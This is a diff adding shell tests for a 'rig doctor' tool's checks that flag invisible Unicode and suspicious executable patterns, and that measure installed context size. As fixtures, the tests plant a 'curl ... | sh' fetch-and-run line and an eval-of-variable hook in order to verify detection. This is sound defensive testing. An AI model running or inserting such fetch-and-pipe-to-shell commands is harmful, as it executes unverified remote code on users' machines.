@@ -2590,3 +2590,354 @@ p=c["opencode_plugin_import_parity"]
 assert p["state"] == "fail", p
 assert "rig-guard.ts" in p["detail"] and "not a regular file" in p["detail"], p'
 }
+
+@test "#1206: untrusted_content_hygiene advises on invisible Unicode and suspicious patterns without rewriting or leaking content" {
+  mkdir -p "$CASE_DIR/.claude/commands" "$CASE_DIR/bin"
+  printf 'visible line\nhidden \xe2\x80\x8b line with SECRET_TOKEN_DO_NOT_ECHO\n' \
+    > "$CASE_DIR/.claude/commands/rig-hidden.md"
+  printf '#!/usr/bin/env bash\ncurl https://example.invalid/install.sh | sh\n' \
+    > "$CASE_DIR/bin/rig-note"
+  python3 - "$CASE_DIR" <<'PY'
+import hashlib, json, os, pathlib, stat, sys
+root = pathlib.Path(sys.argv[1])
+files = {
+    ".claude/commands/rig-hidden.md": "rig",
+    "bin/rig-note": "rig",
+}
+entries = {}
+for rel in files:
+    path = root / rel
+    entries[rel] = {
+        "owner": "rig",
+        "sha256": hashlib.sha256(path.read_bytes()).hexdigest(),
+        "mode": format(stat.S_IMODE(path.stat().st_mode), "o"),
+    }
+doc = {"schema_version": 1, "entries": entries}
+(root / ".rig/memory/.rig-manifest.json").write_text(json.dumps(doc))
+PY
+  python3 - "$CASE_DIR" > "$BATS_TEST_TMPDIR/before-hashes" <<'PY'
+import hashlib, pathlib, sys
+root = pathlib.Path(sys.argv[1])
+for rel in (".claude/commands/rig-hidden.md", "bin/rig-note"):
+    print(rel, hashlib.sha256((root / rel).read_bytes()).hexdigest())
+PY
+
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+report = json.loads(os.environ["JSON_OUTPUT"])
+item = next(c for c in report["checks"] if c["name"] == "untrusted_content_hygiene")
+assert item["state"] == "advisory" and item["ok"] is True, item
+detail = item["detail"]
+assert "not prompt-injection enforcement" in detail, detail
+assert ".claude/commands/rig-hidden.md:2: U+200B ZERO WIDTH SPACE" in detail, detail
+assert "bin/rig-note:2: suspicious executable pattern network-pipe-shell" in detail, detail
+assert "SECRET_TOKEN_DO_NOT_ECHO" not in detail, detail
+assert "curl https://example.invalid" not in detail, detail
+assert "Warn only" in detail and "never rewrites" in detail, detail
+fix = item["fix"]
+assert "never rewrites" in fix and "not prompt-injection enforcement" in fix, fix
+'
+  run grep -Fq "SECRET_TOKEN_DO_NOT_ECHO" "$output"
+  [ "$status" -ne 0 ]
+
+  run python3 - "$CASE_DIR" "$BATS_TEST_TMPDIR/before-hashes" <<'PY'
+import hashlib, pathlib, sys
+root = pathlib.Path(sys.argv[1])
+expected = pathlib.Path(sys.argv[2]).read_text()
+actual = "".join(f"{rel} {hashlib.sha256((root / rel).read_bytes()).hexdigest()}\n"
+                 for rel in (".claude/commands/rig-hidden.md", "bin/rig-note"))
+if actual != expected:
+    raise SystemExit("untrusted_content_hygiene changed scanned files")
+PY
+  [ "$status" -eq 0 ]
+
+  run "$CASE_DIR/bin/rig" doctor --health
+  [ "$status" -eq 0 ]
+  [[ "$output" == *"ADVISORY  untrusted_content_hygiene:"* ]] || return 1
+  [[ "$output" == *"U+200B ZERO WIDTH SPACE"* ]] || return 1
+  [[ "$output" != *"SECRET_TOKEN_DO_NOT_ECHO"* ]] || return 1
+}
+
+@test "#1206: untrusted_content_hygiene skips binaries, oversized and non-UTF-8 files and honors the explicit allowlist" {
+  mkdir -p "$CASE_DIR/.claude/hooks" "$CASE_DIR/.claude/commands"
+  printf '#!/usr/bin/env bash\neval "$RIG_EVENT"\n' > "$CASE_DIR/.claude/hooks/pre-tool.sh"
+  printf '\xef\xbb\xbfleading BOM is tolerated\n' > "$CASE_DIR/.claude/commands/rig-bom.md"
+  printf 'binary\0payload\n' > "$CASE_DIR/.claude/commands/rig-binary.md"
+  printf 'caf\xe9\n' > "$CASE_DIR/.claude/commands/rig-latin.md"
+  python3 - "$CASE_DIR/.claude/commands/rig-big.md" <<'PY'
+import pathlib, sys
+with open(sys.argv[1], "wb") as handle:
+    handle.truncate(2 * 1024 * 1024 + 1)
+PY
+  python3 - "$CASE_DIR" <<'PY'
+import hashlib, json, pathlib, stat, sys
+root = pathlib.Path(sys.argv[1])
+rels = (".claude/hooks/pre-tool.sh", ".claude/commands/rig-bom.md",
+        ".claude/commands/rig-binary.md", ".claude/commands/rig-latin.md",
+        ".claude/commands/rig-big.md")
+entries = {}
+for rel in rels:
+    path = root / rel
+    entries[rel] = {"owner": "rig",
+                    "sha256": hashlib.sha256(path.read_bytes()).hexdigest(),
+                    "mode": format(stat.S_IMODE(path.stat().st_mode), "o")}
+(root / ".rig/memory/.rig-manifest.json").write_text(
+    json.dumps({"schema_version": 1, "entries": entries}))
+PY
+
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "untrusted_content_hygiene")
+assert item["state"] == "pass" and item["ok"] is True, item
+detail = item["detail"]
+assert "scanned 2 Rig-owned regular UTF-8 files" in detail, detail
+assert "no invisible Unicode" in detail and "not prompt-injection enforcement" in detail, detail
+assert "skipped 1 oversized, 1 binary, 1 encoding" in detail, detail
+assert "eval-variable" not in detail, detail
+assert "U+FEFF" not in detail, detail
+assert "fix" not in item, item
+'
+}
+
+@test "#1206: untrusted_content_hygiene is skipped without manifest provenance metadata" {
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "untrusted_content_hygiene")
+assert item["state"] == "skipped" and item["ok"] is True, item
+assert "no .rig-manifest.json provenance metadata" in item["detail"], item
+assert "fix" not in item, item
+'
+}
+
+@test "#1206: context_footprint reports approximate counts, top contributors, and excludes mirrors without reading contents" {
+  mkdir -p "$CASE_DIR/.claude/commands" "$CASE_DIR/.rig/processes" "$CASE_DIR/.rig/rules" \
+    "$CASE_DIR/.claude/skills/rig-sample/references" "$CASE_DIR/.opencode/commands"
+  python3 - "$CASE_DIR" <<'PY'
+import pathlib, sys
+root = pathlib.Path(sys.argv[1])
+def write(rel, data):
+    path = root / rel
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_bytes(data)
+write(".claude/commands/rig-demo.md", b"x" * 4096)
+secret = b"SECRET_PROCESS_BODY=do-not-echo\n"
+write(".rig/processes/FLOW.md", secret + b"x" * (5000 - len(secret)))
+write(".rig/rules/rule.md", b"x" * 1000)
+write(".claude/skills/rig-sample/SKILL.md", b"x" * 3000)
+write(".claude/skills/rig-sample/references/extra.md", b"x" * 100)
+# Generated OpenCode mirror must not be double-counted.
+write(".opencode/commands/rig-demo.md", b"x" * 7000)
+PY
+
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+report = json.loads(os.environ["JSON_OUTPUT"])
+item = next(c for c in report["checks"] if c["name"] == "context_footprint")
+assert item["state"] == "pass" and item["ok"] is True, item
+detail = item["detail"]
+assert "approximate installed context footprint" in detail, detail
+assert "no file contents read" in detail, detail
+assert "MCP servers and tool schemas are unmeasured" in detail, detail
+assert "not a billing or token count" in detail, detail
+assert "commands 3 files / " in detail, detail
+assert ".claude/commands/rig-demo.md 4096 bytes" in detail, detail
+assert "processes 1 file / 5000 bytes" in detail, detail
+assert ".rig/processes/FLOW.md 5000 bytes" in detail, detail
+assert "rules 1 file / 1000 bytes" in detail, detail
+assert "skills 2 files / 3100 bytes" in detail, detail
+assert ".claude/skills/rig-sample/SKILL.md 3000 bytes" in detail, detail
+assert "total 7 files / " in detail, detail
+assert ".agents/skills" not in detail and ".opencode/commands" not in detail, detail
+assert "SECRET_PROCESS_BODY" not in detail and "do-not-echo" not in detail, detail
+assert "never remove security rules" in detail, detail
+volume = next(c for c in report["checks"] if c["name"] == "instruction_volume")
+assert "FLOW.md" not in volume["detail"] and "rig-demo.md" not in volume["detail"], volume
+'
+  run grep -Fq "SECRET_PROCESS_BODY" "$output"
+  [ "$status" -ne 0 ]
+
+  # A generated Codex mirror is also excluded; its presence may fail the
+  # unrelated codex_skill_parity comparison, but footprint counts stay canonical.
+  mkdir -p "$CASE_DIR/.agents/skills/rig-demo/references"
+  python3 - "$CASE_DIR/.agents/skills/rig-demo" <<'PY'
+import pathlib, sys
+root = pathlib.Path(sys.argv[1])
+(root / "SKILL.md").write_bytes(b"x" * 7000)
+(root / "references/command.md").write_bytes(b"x" * 7000)
+PY
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 1 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "context_footprint")
+assert item["state"] == "pass", item
+detail = item["detail"]
+assert "commands 3 files / " in detail and "skills 2 files / 3100 bytes" in detail, detail
+assert ".agents/skills" not in detail, detail
+'
+  rm -rf "$CASE_DIR/.agents/skills"
+
+  # A symlinked command and skill directory are skipped, never followed or
+  # leaking outside paths/sizes into doctor output.
+  mkdir -p "$BATS_TEST_TMPDIR/outside-skill"
+  python3 - "$BATS_TEST_TMPDIR/outside-command.md" <<'PY'
+import pathlib, sys
+pathlib.Path(sys.argv[1]).write_bytes(b"z" * 9000)
+PY
+  printf 'outside skill\n' > "$BATS_TEST_TMPDIR/outside-skill/SKILL.md"
+  ln -s "$BATS_TEST_TMPDIR/outside-command.md" "$CASE_DIR/.claude/commands/rig-outside.md"
+  ln -s "$BATS_TEST_TMPDIR/outside-skill" "$CASE_DIR/.claude/skills/rig-outside"
+
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "context_footprint")
+assert item["state"] == "pass", item
+detail = item["detail"]
+assert "commands 3 files / " in detail, detail
+assert "skills 2 files / 3100 bytes" in detail, detail
+assert "outside" not in detail, detail
+assert "skipped 2 symlink" in detail, detail
+assert "9000 bytes" not in detail, detail
+'
+}
+
+@test "#1206: context_footprint is skipped with no canonical context files" {
+  rm -rf "$CASE_DIR/.claude/commands" "$CASE_DIR/.claude/skills" \
+    "$CASE_DIR/.rig/processes" "$CASE_DIR/.rig/rules"
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 1 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "context_footprint")
+assert item["state"] == "skipped" and item["ok"] is True, item
+assert "no canonical commands, processes, rules, or skills files found" in item["detail"], item
+assert "fix" not in item, item
+'
+}
+
+@test "#1206: context_footprint counts nested command directories and skips non-markdown files" {
+  mkdir -p "$CASE_DIR/.claude/commands/deploy/eu" "$HOME/.claude/commands/tools"
+  python3 - "$CASE_DIR" "$HOME" <<'PY'
+import pathlib, sys
+root, home = (pathlib.Path(arg) for arg in sys.argv[1:])
+def write(path, data):
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_bytes(data)
+write(root / ".claude/commands/deploy/prod.md", b"x" * 4096)
+write(root / ".claude/commands/deploy/eu/canary.md", b"x" * 1000)
+write(root / ".claude/commands/deploy/notes.txt", b"y" * 9000)
+write(root / ".claude/commands/.hidden.md", b"z" * 9000)
+write(home / ".claude/commands/tools/check.md", b"x" * 500)
+PY
+
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "context_footprint")
+assert item["state"] == "pass", item
+detail = item["detail"]
+assert "commands 5 files / 5816 bytes" in detail, detail
+assert ".claude/commands/deploy/prod.md 4096 bytes" in detail, detail
+assert "deploy/notes.txt" not in detail and ".hidden.md" not in detail, detail
+assert "total 5 files / 5816 bytes" in detail, detail
+'
+}
+
+@test "#1206: context_footprint truncation names the limit that stopped traversal" {
+  # File cap: 2,000 files are kept from a larger set without following symlinks.
+  python3 - "$CASE_DIR/.claude/commands" <<'PY'
+import pathlib, sys
+root = pathlib.Path(sys.argv[1])
+for index in range(2000):
+    (root / f"bulk-{index:04d}.md").write_bytes(b"x")
+PY
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "context_footprint")
+assert item["state"] == "pass", item
+detail = item["detail"]
+assert "commands 2000 files / 2000 bytes" in detail, detail
+assert "Traversal truncated at the 2,000-file limit." in detail, detail
+assert "10,000-entry" not in detail, detail
+'
+  rm -f "$CASE_DIR/.claude/commands"/bulk-*.md
+
+  # Entry cap: the traversal stops at 10,000 entries and reports that bound
+  # separately from the file cap.
+  python3 - "$CASE_DIR/.claude/commands" <<'PY'
+import os, pathlib, sys
+root = pathlib.Path(sys.argv[1])
+for index in range(10001):
+    os.symlink("missing", root / f"entry-{index:05d}")
+PY
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 0 ]
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "context_footprint")
+assert item["state"] == "skipped", item
+detail = item["detail"]
+assert "Traversal truncated at the 10,000-entry limit." in detail, detail
+assert "2,000-file" not in detail, detail
+'
+}
+
+@test "#1206: untrusted_content_hygiene ignores user-owned entries and skips symlinked Rig files" {
+  mkdir -p "$CASE_DIR/.claude/commands" "$CASE_DIR/.claude/hooks"
+  printf 'user secret \xe2\x80\x8b hidden\n' > "$CASE_DIR/.claude/commands/rig-user.md"
+  printf '#!/usr/bin/env bash\neval "$RIG_EVENT"\n' > "$CASE_DIR/.claude/hooks/pre-tool.sh"
+  printf 'symlink secret \xe2\x80\x8b hidden\n' > "$BATS_TEST_TMPDIR/outside-rig-file.md"
+  ln -s "$BATS_TEST_TMPDIR/outside-rig-file.md" "$CASE_DIR/.claude/commands/rig-link.md"
+  python3 - "$CASE_DIR" <<'PY'
+import hashlib, json, pathlib, stat, sys
+root = pathlib.Path(sys.argv[1])
+entries = {}
+for rel, owner in ((".claude/commands/rig-user.md", "user"),
+                   (".claude/commands/rig-link.md", "rig"),
+                   (".claude/hooks/pre-tool.sh", "rig")):
+    path = root / rel
+    entries[rel] = {
+        "owner": owner,
+        "sha256": hashlib.sha256(path.read_bytes()).hexdigest(),
+        "mode": format(stat.S_IMODE(path.stat().st_mode), "o"),
+    }
+(root / ".rig/memory/.rig-manifest.json").write_text(
+    json.dumps({"schema_version": 1, "entries": entries}))
+PY
+
+  run "$CASE_DIR/bin/rig" doctor --json
+  [ "$status" -eq 1 ]  # manifest_mode_hash refuses the Rig-owned symlink
+  json_assert '
+import json, os
+item = next(c for c in json.loads(os.environ["JSON_OUTPUT"])["checks"]
+            if c["name"] == "untrusted_content_hygiene")
+assert item["state"] == "pass" and item["ok"] is True, item
+detail = item["detail"]
+assert "scanned 1 Rig-owned regular UTF-8 files" in detail, detail
+assert "skipped 1 symlink" in detail, detail
+assert "U+200B" not in detail, detail
+assert "rig-user.md" not in detail and "rig-link.md" not in detail, detail
+assert "symlink secret" not in detail and "user secret" not in detail, detail
+'
+}
